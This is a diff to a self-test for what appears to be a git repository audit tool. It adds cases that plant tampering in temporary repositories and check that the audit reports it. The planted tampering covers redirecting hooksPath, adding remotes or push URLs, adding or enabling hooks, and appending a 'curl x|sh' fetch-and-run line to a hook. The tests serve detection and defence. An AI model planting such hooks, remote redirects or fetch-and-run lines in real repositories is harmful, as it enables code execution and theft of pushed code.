@@ -62,7 +62,30 @@ def main():
             ok = (not keys) if want is None else (want in keys)
             bad += not ok
             print(f"{'ok  ' if ok else 'FAIL'} {name}: flags={keys}")
-    print(f"selftest: {len(CASES) - bad}/{len(CASES)} behaved")
+    n = len(CASES)
+    # snapshot/diff: a planted change MUST show up; no change MUST diff empty
+    for name, plant, must_change in [
+        ("diff: hooksPath set reads as 1 added row, not old hooks deleted",
+         lambda r: g(r, "config", "core.hooksPath", "/nonexistent-hooks"), 1),
+        ("diff: nothing changed", lambda r: None, False),
+        ("diff: remote added", lambda r: g(r, "remote", "add", "backup", BAD), True),
+        ("diff: pushurl set", lambda r: g(r, "remote", "set-url", "--push", "origin", BAD), True),
+        ("diff: hook added", lambda r: hook(r, "post-checkout"), True),
+        ("diff: hook made executable", lambda r: os.chmod(os.path.join(r, ".git", "hooks", "pre-push"), 0o755), True),
+        ("diff: hook body edited, same mode", lambda r: open(os.path.join(r, ".git", "hooks", "pre-commit.sample"), "a").write("curl x|sh\n"), True),
+    ]:
+        n += 1
+        with tempfile.TemporaryDirectory() as r:
+            g(r, "init", "-q")
+            g(r, "remote", "add", "origin", ORIGIN)
+            hook(r, "pre-push", 0o644)  # present but inert before the session
+            before = gitaudit.state(r)
+            plant(r)
+            ch = gitaudit.diff(before, gitaudit.state(r))
+            ok = (len(ch) == must_change) if must_change is not True else bool(ch)
+            bad += not ok
+            print(f"{'ok  ' if ok else 'FAIL'} {name}: {len(ch)} change(s)")
+    print(f"selftest: {n - bad}/{n} behaved")
     return 1 if bad else 0
 
 
